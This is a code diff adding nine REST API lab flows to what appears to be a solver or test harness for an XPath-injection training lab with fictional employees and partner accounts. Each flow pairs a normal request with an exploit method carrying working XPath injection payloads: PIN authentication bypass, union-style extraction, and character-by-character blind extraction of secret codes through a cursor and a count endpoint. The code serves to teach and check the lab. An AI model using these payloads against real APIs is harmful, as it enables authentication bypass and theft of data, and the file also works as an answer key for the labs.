@@ -6,6 +6,8 @@ lab's alphabet with the XPath 1.0 index trick, about five requests per character
 """
 from __future__ import annotations
 
+import base64
+import json
 import re
 import time
 import urllib.parse
@@ -373,6 +375,184 @@ class Api02(Flow):
         return "DOC-2026-0203" in r.text
 
 
+# --------------------------------------------------------------------------------------- REST API labs (PLAN §13)
+def b64url_json(value: dict) -> str:
+    return base64.urlsafe_b64encode(json.dumps(value).encode()).decode().rstrip("=")
+
+
+class RestFlow(Flow):
+    """A Workplace REST API lab: jordan.reyes calls /api/v2 with a bearer token from /api/auth/token."""
+
+    def token(self, p: Portal) -> str:
+        if not getattr(p, "_bearer", None):
+            p._bearer = p.api_token("jordan.reyes")
+        return p._bearer
+
+
+class Rest01(RestFlow):
+    def legit(self, p):
+        r = p.rest("GET", "/api/v2/sites/TOR/employees", self.token(p))
+        assert r.status_code == 200 and r.json()["count"] > 0 and "Felix Hartmann" not in r.text
+
+    def exploit(self, p):
+        r = p.rest("GET", "/api/v2/sites/" + q("x' or @id='E1196", safe="") + "/employees", self.token(p))
+        return r.status_code == 200 and "Felix Hartmann" in r.text
+
+
+class Rest02(RestFlow):
+    def sandbox_pin(self, p) -> int:
+        doc = p.get("/api/v2/openapi.json").json()
+        example = doc["paths"]["/partner/sessions"]["post"]["requestBody"]["content"]["application/json"]["schema"]
+        return example["properties"]["pin"]["example"]
+
+    def legit(self, p):
+        r = p.rest("POST", "/api/v2/partner/sessions", json_body={"account": 10023, "pin": self.sandbox_pin(p)})
+        assert r.status_code == 201 and r.json()["account"]["company"].startswith("Fennwick"), r.text
+        me = p.rest("GET", "/api/v2/partner/account", r.json()["token"])
+        assert me.status_code == 200 and me.json()["account"]["number"] == "CA-10023"
+        r = p.rest("POST", "/api/v2/partner/sessions", json_body={"account": 10469, "pin": 11111111})
+        assert r.status_code == 401
+
+    def exploit(self, p):
+        r = p.rest("POST", "/api/v2/partner/sessions", json_body={"account": 10469, "pin": "0 or number='CA-10469'"})
+        if r.status_code != 201:
+            return False
+        me = p.rest("GET", "/api/v2/partner/account", r.json()["token"])
+        return "Stonebridge Energy" in me.text and me.json()["account"]["number"] == "CA-10469"
+
+
+class Rest03(RestFlow):
+    def legit(self, p):
+        r = p.rest("GET", "/api/v2/departments/FIN?fields=name,head,cost-centre", self.token(p))
+        assert r.status_code == 200 and r.json()["fields"] == {"name": "Finance", "head": "Priya Natarajan",
+                                                               "cost-centre": "CC-200"}
+
+    def exploit(self, p):
+        t = self.token(p)
+        r = p.rest("GET", "/api/v2/departments/LEGAL?fields=" + q("name(/*),name(/*/*[3]/*)"), t)
+        assert r.status_code == 200 and "cost-centres" in r.text
+        r = p.rest("GET", "/api/v2/departments/LEGAL?fields=" + q(
+            "name,/intranet/finance/cost-centres/cost-centre[@code='CC-700']/approval/@code"), t)
+        return bool(re.search(r"AP-[A-Z0-9]{10}", r.text))
+
+
+class Rest04(RestFlow):
+    def legit(self, p):
+        t = self.token(p)
+        assert p.rest("GET", "/api/v2/customers/C-20402/balance", t).json()["annual_value"] == 26500
+        assert p.rest("GET", "/api/v1/customer-balance?customer=C-20402", t).json()["annualValue"] == 26500
+
+    def exploit(self, p):
+        t = self.token(p)
+        r = p.rest("GET", "/api/v1/customer-balance?customer=" + q("C-20402'"), t)
+        assert r.status_code >= 400
+        r = p.rest("GET", "/api/v1/customer-balance?customer=" + q(
+            "x']/billing/annual-value | /crm/integrations/payments/settlement/@account-ref | /crm/customers/customer[@id='x"), t)
+        return bool(re.search(r"STL-[A-Z0-9]{10}", r.text))
+
+
+class Rest05(RestFlow):
+    def legit(self, p):
+        t = self.token(p)
+        first = p.rest("GET", "/api/v2/documents?type=policy&limit=5", t).json()
+        assert len(first["items"]) == 5 and first["next"]
+        second = p.rest("GET", "/api/v2/documents?limit=5&cursor=" + first["next"], t).json()
+        assert second["items"] and second["items"][0]["id"] != first["items"][0]["id"]
+        assert all(item["id"] != "DOC-2026-0064" for item in first["items"] + second["items"])
+
+    def oracle(self, p, cond):
+        cursor = b64url_json({"t": f"policy' and ({cond}) and 'a'='a", "o": 0})
+        r = p.rest("GET", "/api/v2/documents?limit=1&cursor=" + cursor, self.token(p))
+        return r.status_code == 200 and bool(r.json()["items"])
+
+    def exploit(self, p):
+        assert self.oracle(p, "'a'='a'") and not self.oracle(p, "'a'='b'")
+        s = secret_spec("rest-document-feed-cursor")
+        code = extract(lambda c: self.oracle(p, c), "/registry/document[@id='DOC-2026-0064']/release/@code",
+                       s["alphabet"], s["length"])
+        r = p.rest("POST", "/api/v2/documents/DOC-2026-0064/release", self.token(p), json_body={"code": code})
+        return r.status_code == 200 and "Supplier Security Policy" in r.text
+
+
+class Rest06(RestFlow):
+    PAYLOAD = "E1002' or 'a'='b']/hr-record | /directory/employee[@id='x"
+
+    def batch(self, p, path):
+        return p.rest("POST", "/api/v2/batch", self.token(p),
+                      json_body={"requests": [{"id": "a", "method": "GET", "path": path}]})
+
+    def legit(self, p):
+        r = p.rest("GET", "/api/v2/employees/E1004/card", self.token(p))
+        assert r.status_code == 200 and r.json()["card"]["title"] == "Chief Technology Officer"
+        r = self.batch(p, "/employees/E1004/card")
+        assert r.status_code == 200 and r.json()["responses"][0]["body"]["card"]["title"] == "Chief Technology Officer"
+        assert p.rest("GET", "/api/v2/employees/E1002%27/card", self.token(p)).status_code == 400
+
+    def exploit(self, p):
+        r = self.batch(p, "/employees/" + q(self.PAYLOAD, safe="") + "/card")
+        return r.status_code == 200 and bool(re.search(r"ER-[A-Z0-9]{10}", r.text))
+
+
+class Rest07(RestFlow):
+    def put_territory(self, p, region):
+        return p.rest("POST", "/api/v2/me/territory", self.token(p), json_body={"region": region},
+                      headers={"X-HTTP-Method-Override": "PUT"})
+
+    def legit(self, p):
+        r = p.rest("PUT", "/api/v2/me/territory", self.token(p), json_body={"region": "NA"})
+        assert r.status_code == 405                         # the edge forwards GET and POST only
+        assert self.put_territory(p, "NA").status_code == 200
+        r = p.rest("GET", "/api/v2/me/pipeline", self.token(p))
+        assert r.status_code == 200 and r.json()["customers"] and "Marlowe Trading" not in r.text
+
+    def exploit(self, p):
+        r = self.put_territory(p, "NA' or @id='C-20555' or 'a'='b")
+        assert "Marlowe Trading" not in r.text              # nothing happens when it is stored
+        return "Marlowe Trading" in p.rest("GET", "/api/v2/me/pipeline", self.token(p)).text
+
+
+class Rest08(RestFlow):
+    def search(self, p, body, content_type):
+        return p.rest("POST", "/api/v2/documents/search", self.token(p), body=body, content_type=content_type)
+
+    def legit(self, p):
+        r = self.search(p, json.dumps({"keywords": "security", "type": "policy"}), "application/json")
+        assert r.status_code == 200 and r.json()["count"] > 0
+        x = self.search(p, "<search><keywords>security</keywords><type>policy</type></search>", "application/xml")
+        assert x.json() == r.json()
+        assert self.search(p, json.dumps({"keywords": "x') or ('1'='1"}), "application/json").status_code == 400
+
+    def exploit(self, p):
+        r = self.search(p, "<search><keywords>x') or @id='DOC-2026-0227' or contains(title,'x</keywords></search>",
+                        "application/xml")
+        return r.status_code == 200 and "DOC-2026-0227" in r.text
+
+
+class Rest09(RestFlow):
+    PASS = "/directory/succession/plan[@id='SP-03']/@passphrase"
+
+    def count(self, p, **params):
+        r = p.rest("GET", "/api/v2/internal/headcount?" + urllib.parse.urlencode(params), self.token(p))
+        assert r.status_code == 200, r.text
+        return r.json()["count"]
+
+    def legit(self, p):
+        assert 0 < self.count(p, department="FIN") < self.count(p)
+        assert "/internal/headcount" not in p.get("/api/v2/openapi.json").text
+        assert "/internal/headcount" in p.get("/api/v2/api-docs").text
+
+    def exploit(self, p):
+        s = secret_spec("rest-internal-headcount-count")
+        length = self.count(p, where=f"position() <= string-length({self.PASS})")
+        assert length == len(s["prefix"]) + s["length"]
+        value = s["prefix"] + "".join(
+            s["alphabet"][self.count(p, where=f"position() <= string-length(substring-before('{s['alphabet']}', "
+                                              f"substring({self.PASS},{n},1)))")]
+            for n in range(len(s["prefix"]) + 1, length + 1))
+        r = p.rest("POST", "/api/v2/briefings/SP-03/open", self.token(p), json_body={"passphrase": value})
+        return r.status_code == 200 and "Chief Financial Officer" in r.text
+
+
 FLOWS = {
     "auth-employee-signin": Auth01(), "auth-customer-portal": Auth02(), "basic-employee-directory": Inj01(),
     "basic-department-lookup": Inj02(), "basic-project-year-filter": Inj03(), "extract-profile-sections": Ext01(),
@@ -381,6 +561,10 @@ FLOWS = {
     "error-password-recovery": Err02(), "xpath1-org-chart-traversal": Xp01(), "xpath1-expert-search-axes": Xp02(),
     "second-order-saved-searches": So01(), "second-order-report-builder": So02(), "api-employee-lookup": Api01(),
     "api-document-search": Api02(),
+    "rest-site-directory-path": Rest01(), "rest-partner-pin-types": Rest02(), "rest-department-field-selection": Rest03(),
+    "rest-legacy-v1-balance": Rest04(), "rest-document-feed-cursor": Rest05(), "rest-batch-employee-cards": Rest06(),
+    "rest-territory-method-override": Rest07(), "rest-search-content-types": Rest08(),
+    "rest-internal-headcount-count": Rest09(),
 }
 
 
